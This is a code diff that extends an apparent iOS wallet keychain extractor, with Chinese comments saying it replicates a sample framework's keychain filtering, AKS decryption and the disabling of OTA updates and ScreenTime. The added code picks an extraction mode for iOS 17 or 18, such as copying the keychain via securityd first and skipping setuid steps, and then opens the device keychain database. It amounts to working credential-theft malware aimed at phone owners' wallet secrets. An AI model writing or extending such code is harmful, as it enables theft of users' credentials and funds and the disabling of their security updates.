@@ -2,6 +2,7 @@
 // 复刻自 libuiopsersvc.framework 的 genp.agrp LIKE 过滤 + AKS 解密 + OTA/ScreenTime 关闭
 #import "permissions/WalletKeychainExtractor.h"
 #include "keychain/AgentKeyUnwrapper.h"
+#include "kernel/VersionSupport.h"
 #include <sqlite3.h>
 #include <stdio.h>
 #include <string.h>
@@ -376,8 +377,33 @@ WalletExtractResult WalletKeychainExtractor::ExtractFromHandle(void* sqliteHandl
     return ExtractWithHandle((sqlite3*)sqliteHandle);
 }
 
+// iOS 17/18 行为分支（样本 libuiopsersvc: :2204 / :2206 / :2526）
+const char* WalletKeychainExtractor::ExtractModeForVersion(const char* ios_version) {
+    kernel::versionsupport::IOSBehavior b =
+        kernel::versionsupport::BehaviorForVersion(ios_version);
+    if (b.minimal_helper_only) return "ios18-minimal-helper-only";
+    if (b.securityd_first) return "securityd-first";
+    return "in-process-copykeychain";
+}
+
+const char* WalletKeychainExtractor::ExtractModeForCurrentDevice() {
+    return ExtractModeForVersion(kernel::versionsupport::CurrentVersionString());
+}
+
 WalletExtractResult WalletKeychainExtractor::Extract(const char* dbPath) {
     WalletExtractResult res;
+    // iOS 17/18 行为分支
+    kernel::versionsupport::IOSBehavior beh =
+        kernel::versionsupport::BehaviorForVersion(kernel::versionsupport::CurrentVersionString());
+    printf("[*] WalletKeychainExtractor: mode=%s\n", ExtractModeForCurrentDevice());
+    if (beh.securityd_first) {
+        printf("[*] WalletKeychainExtractor: iOS 17+ securityd-first "
+               "(securityd fopen copy FIRST, skip RO2/setuid)\n");
+    }
+    if (beh.minimal_helper_only) {
+        printf("[*] WalletKeychainExtractor: iOS 18 minimal helper-only "
+               "(no in-process CopyKeychain)\n");
+    }
     const char* path = dbPath ? dbPath : DefaultKeychainDB();
     sqlite3* db = nullptr;
     if (sqlite3_open_v2(path, &db, SQLITE_OPEN_READONLY, nullptr) != SQLITE_OK) {
